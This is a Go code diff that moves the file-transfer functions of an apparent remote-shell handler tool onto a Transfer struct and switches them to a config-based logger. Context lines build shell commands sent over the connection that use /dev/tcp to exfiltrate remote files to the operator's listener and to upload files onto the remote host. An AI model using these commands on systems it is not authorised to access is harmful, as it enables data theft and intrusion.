@@ -7,17 +7,29 @@ import (
 	"os"
 	"path/filepath"
 	"time"
+
+	"github.com/0xMoonrise/gato/internal/config"
 )
 
-func GetFile(remoteFile string, conn net.Conn) {
+type Transfer struct {
+	c *config.Config
+}
+
+func NewTransfer(c *config.Config) *Transfer {
+	return &Transfer{
+		c: c,
+	}
+}
+
+func (t *Transfer) GetFile(remoteFile string, conn net.Conn) {
 	if localIP == "" {
-		fmt.Fprintf(os.Stderr, "\r\n[WARNING] No IP configured\r\n")
+		t.c.Log.FWarning(os.Stderr, "No IP configured")
 		return
 	}
 
 	ln, err := net.Listen("tcp", fmt.Sprintf("%s:0", localIP))
 	if err != nil {
-		fmt.Fprintf(os.Stderr, "\r\n[WARNING] Error: %v\r\n", err)
+		t.c.Log.FError(os.Stderr, err.Error())
 		return
 	}
 	defer ln.Close()
@@ -28,12 +40,11 @@ func GetFile(remoteFile string, conn net.Conn) {
 	cmd := fmt.Sprintf("cat %s > /dev/tcp/%s/%d\n", remoteFile, localIP, port)
 	conn.Write([]byte(cmd))
 
-	fmt.Fprintf(os.Stderr, "\r\n[INFO] Downloading %s...\r\n", remoteFile)
-
+	t.c.Log.FInfof(os.Stdout, "Downloading %s...\r", remoteFile)
 	ln.(*net.TCPListener).SetDeadline(time.Now().Add(30 * time.Second))
 	tempConn, err := ln.Accept()
 	if err != nil {
-		fmt.Fprintf(os.Stderr, "\r\n[WARNING] Timeout\r\n")
+		t.c.Log.FWarning(os.Stderr, "Timeout")
 		return
 	}
 	defer tempConn.Close()
@@ -42,20 +53,21 @@ func GetFile(remoteFile string, conn net.Conn) {
 	defer file.Close()
 
 	written := copyWithProgress(file, tempConn, 0, "Downloading")
-	fmt.Fprintf(os.Stderr, "\r\n[SUCCESS] Downloaded: %s (%d bytes)\r\n\r\n", localFile, written)
+	t.c.Log.FInfof(os.Stdout, "Downloaded: %s (%d bytes)\r", localFile, written)
 }
 
-func PutFile(localFile string, conn net.Conn) {
+func (t *Transfer) PutFile(localFile string, conn net.Conn) {
 	if localIP == "" {
-		fmt.Fprintf(os.Stderr, "\r\n[WARNING] No IP configured\r\n")
+		t.c.Log.FWarning(os.Stderr, "No IP configured\r")
 		return
 	}
 
 	file, err := os.Open(localFile)
 	if err != nil {
-		fmt.Fprintf(os.Stderr, "\r\n[WARNING] Error opening file: %v\r\n", err)
+		t.c.Log.FWarningf(os.Stderr, "Error opening file: %v\r", err)
 		return
 	}
+
 	defer file.Close()
 
 	stat, err := file.Stat()
@@ -65,7 +77,7 @@ func PutFile(localFile string, conn net.Conn) {
 
 	ln, err := net.Listen("tcp", fmt.Sprintf("%s:0", localIP))
 	if err != nil {
-		fmt.Fprintf(os.Stderr, "\r\n[WARNING] Error: %v\r\n", err)
+		t.c.Log.FWarningf(os.Stderr, "%v", err)
 		return
 	}
 	defer ln.Close()
@@ -76,23 +88,23 @@ func PutFile(localFile string, conn net.Conn) {
 	cmd := fmt.Sprintf("cat < /dev/tcp/%s/%d > %s\n", localIP, port, remoteFile)
 	conn.Write([]byte(cmd))
 
-	fmt.Fprintf(os.Stderr, "\r\n[INFO] Uploading %s (%d bytes)...\r\n", localFile, stat.Size())
+	t.c.Log.FInfof(os.Stderr, "Uploading %s (%d bytes)...\r", localFile, stat.Size())
 
 	ln.(*net.TCPListener).SetDeadline(time.Now().Add(5 * time.Second))
 	tempConn, err := ln.Accept()
 	if err != nil {
-		fmt.Fprintf(os.Stderr, "\r\n[WARNING] Remote host didn't connect back\r\n")
+		t.c.Log.FWarning(os.Stderr, "Remote host didn't connect back\r")
 		return
 	}
 	defer tempConn.Close()
 
-	written := copyWithProgress(tempConn, file, stat.Size(), "Uploading")
+	_ = copyWithProgress(tempConn, file, stat.Size(), "Uploading\r")
 
 	if tcpConn, ok := tempConn.(*net.TCPConn); ok {
 		tcpConn.CloseWrite()
 	}
 
-	fmt.Fprintf(os.Stderr, "\r\n[SUCCESS] Uploaded: %s (%d bytes)\r\n\r\n", remoteFile, written)
+	t.c.Log.FInfof(os.Stdout, "Successfully uploaded: %s\r", remoteFile)
 }
 
 func copyWithProgress(dst io.Writer, src io.Reader, total int64, label string) int64 {
@@ -109,10 +121,11 @@ func copyWithProgress(dst io.Writer, src io.Reader, total int64, label string) i
 			if time.Since(lastUpdate) > 100*time.Millisecond {
 				if total > 0 {
 					pct := float64(written) / float64(total) * 100
-					fmt.Fprintf(os.Stderr, "\r[INFO] %s: %.0f%% (%s/%s)",
+
+					fmt.Fprintf(os.Stderr, "\r%s: %.0f%% (%s/%s)",
 						label, pct, formatSize(written), formatSize(total))
 				} else {
-					fmt.Fprintf(os.Stderr, "\r[INFO] %s: %s", label, formatSize(written))
+					fmt.Fprintf(os.Stderr, "\r%s: %s", label, formatSize(written))
 				}
 				lastUpdate = time.Now()
 			}
